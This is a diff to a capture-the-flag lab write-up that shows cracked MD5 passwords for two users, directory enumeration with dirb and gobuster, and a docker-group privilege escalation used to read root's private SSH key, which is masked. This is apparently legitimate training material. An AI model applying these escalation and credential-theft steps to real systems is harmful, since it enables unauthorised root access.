@@ -132,21 +132,194 @@ ping: ) ���(Mr00tf357a0c52799563c7c7b76c1e7543a32)Madmin0d0ea5
 A: n100906
 
 ```bash 
-user: root 
+user: r00t  #not quite root
 hash: f357a0c52799563c7c7b76c1e7543a32 
 cracked hash: n100906
 
+user: admin 
+hash: 0d0ea5111e3c1def594c1684e3b9be84 
+cracked hash: mrsheafy
 ```
 Ran the above question's result for the first user through CrackStation.com. It turned out to be an MD5 hash: <br />
 <img src="images/task3_q_hashpw.png" width="800"><br/>
 
+<img src="images/task4_admin_user.png" width="800"><br/>
 
 
 
 ## Task 3: the root of all evil!  
 
-#### Q: ?
-A: 
+#### Q: What are the first 9 characters of the root user's private SSH key??
+A: MIIEo****
+
+
+More scanning with dirb to find hidden directoryies   
+```bash 
+dirb http://10.66.150.253:31331
+
+-----------------
+DIRB v2.22    
+By The Dark Raver
+-----------------
+
+START_TIME: Sat Nov 28 01:51:43 2026
+URL_BASE: http://10.66.150.253:31331/
+WORDLIST_FILES: /usr/share/dirb/wordlists/common.txt
+
+-----------------
+
+GENERATED WORDS: 4612                                                          
+
+---- Scanning URL: http://10.66.150.253:31331/ ----
+==> DIRECTORY: http://10.66.150.253:31331/css/                                            
++ http://10.66.150.253:31331/favicon.ico (CODE:200|SIZE:15086)                            
+==> DIRECTORY: http://10.66.150.253:31331/images/                                         
++ http://10.66.150.253:31331/index.html (CODE:200|SIZE:6092)                              
+==> DIRECTORY: http://10.66.150.253:31331/javascript/                                     
+==> DIRECTORY: http://10.66.150.253:31331/js/                                             
++ http://10.66.150.253:31331/robots.txt (CODE:200|SIZE:53)                                
++ http://10.66.150.253:31331/server-status (CODE:403|SIZE:281)                            
+                                                                                          
+---- Entering directory: http://10.66.150.253:31331/css/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.                        
+    (Use mode '-w' if you want to scan it anyway)
+                                                                                          
+---- Entering directory: http://10.66.150.253:31331/images/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.                        
+    (Use mode '-w' if you want to scan it anyway)
+                                                                                          
+---- Entering directory: http://10.66.150.253:31331/javascript/ ----
+==> DIRECTORY: http://10.66.150.253:31331/javascript/jquery/                              
+                                                                                          
+---- Entering directory: http://10.66.150.253:31331/js/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.                        
+    (Use mode '-w' if you want to scan it anyway)
+                                                                                          
+---- Entering directory: http://10.66.150.253:31331/javascript/jquery/ ----
++ http://10.66.150.253:31331/javascript/jquery/jquery (CODE:200|SIZE:271756)              
+                                                                                          
+-----------------
+END_TIME: Sat Nov 28 01:51:51 2026
+DOWNLOADED: 13836 - FOUND: 5
+
+```
+
+More enumeration with gobuster:
+```bash 
+gobuster dir -u http://10.66.175.168:31331 -w /usr/share/dirb/wordlists/common.txt
+
+===============================================================
+Gobuster v3.6
+by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://10.66.175.168:31331
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                /usr/share/dirb/wordlists/common.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.6
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+/.htaccess            (Status: 403) [Size: 281]
+/.htpasswd            (Status: 403) [Size: 281]
+/.hta                 (Status: 403) [Size: 281]
+/css                  (Status: 301) [Size: 321] [--> http://10.66.175.168:31331/css/]
+/favicon.ico          (Status: 200) [Size: 15086]
+/images               (Status: 301) [Size: 324] [--> http://10.66.175.168:31331/images/]
+/index.html           (Status: 200) [Size: 6092]
+/javascript           (Status: 301) [Size: 328] [--> http://10.66.175.168:31331/javascript/]
+/js                   (Status: 301) [Size: 320] [--> http://10.66.175.168:31331/js/]
+/robots.txt           (Status: 200) [Size: 53]
+/server-status        (Status: 403) [Size: 281]
+Progress: 4614 / 4615 (99.98%)
+===============================================================
+Finished
+===============================================================
+```
+
+Took a look at the robots.txt file, found /utech_sitemap.txt: 
+```bash 
+curl -s http://10.66.175.168:31331/robots.txt
+Allow: *
+User-Agent: *
+Sitemap: /utech_sitemap.txt
+
+#robots.txt reveals utech_sitemap.txt: 
+curl -s http://10.66.175.168:31331/utech_sitemap.txt
+/
+/index.html
+/what.html
+/partners.html
+```
+
+Opened the above pages in Firefox and found an unlisted login page here:  
+http://10.66.175.168:31331/partners.html <br />
+
+Tested credentials for "r00t" and "admin" users (found earlier) and they worked.<br />
+<img src="images/task4_partners_login.png" width="800"/><br />
+
+found a note left by admin user for r00t user: <br />
+<img src="images/task4_auth_msg.png" width="800"/><br />
+
+SSH'd into the server as r00t and took a look around - turns out the r00t user is part of the docker user group: 
+```bash
+ssh r00t@10.65.180.146 
+#... 
+r00t@ip-10-65-180-146:~$ whoami
+r00t
+r00t@ip-10-65-180-146:~$ id
+uid=1001(r00t) gid=1001(r00t) groups=1001(r00t),116(docker)
+r00t@ip-10-65-180-146:~$ docker images
+REPOSITORY   TAG       IMAGE ID       CREATED       SIZE
+bash         latest    495d6437fc1e   7 years ago   15.8MB
+
+r00t@ip-10-65-180-146:~$ docker run -v /:/mnt -it bash
+bash-5.0# whoami
+root
+bash-5.0# ls -la
+total 64
+drwxr-xr-x    1 root     root          4096 Nov 28 21:43 .
+drwxr-xr-x    1 root     root          4096 Nov 28 21:43 ..
+-rwxr-xr-x    1 root     root             0 Nov 28 21:43 .dockerenv
+drwxr-xr-x    1 root     root          4096 Mar 20  2019 bin
+drwxr-xr-x    5 root     root           360 Nov 28 21:43 dev
+drwxr-xr-x    1 root     root          4096 Nov 28 21:43 etc
+drwxr-xr-x    2 root     root          4096 Mar  4  2019 home
+#...
+drwxr-xr-x   23 root     root          4096 Nov 28 21:33 mnt
+#...
+bash-5.0# cd mnt/root/
+bash-5.0# ls -la  
+total 60
+drwx------   10 root     root          4096 Oct 26  2025 .
+drwxr-xr-x   23 root     root          4096 Nov 28 21:33 ..
+-rw-------    1 root     root          1136 Oct 26  2025 .bash_history
+-rw-r--r--    1 root     root          3303 Oct 26  2025 .bashrc
+drwx------    2 root     root          4096 Mar 22  2019 .cache
+drwx------    3 root     root          4096 Oct 26  2025 .config
+drwx------    3 root     root          4096 Mar 22  2019 .emacs.d
+drwx------    3 root     root          4096 Mar 22  2019 .gnupg
+drwxr-xr-x    5 root     root          4096 Oct 26  2025 .npm
+drwxr-xr-x    8 root     root          4096 Oct 26  2025 .nvm
+-rw-r--r--    1 root     root           161 Jan  2  2024 .profile
+-rw-------    1 root     root             0 Mar 22  2019 .python_history
+drwx------    2 root     root          4096 Oct 26  2025 .ssh
+#...
+bash-5.0# cd .ssh
+#...
+bash-5.0# cat id_rsa 
+#... 
+MIIEo**** 
+```
+
+
+
+
+
+
+
 
 
 
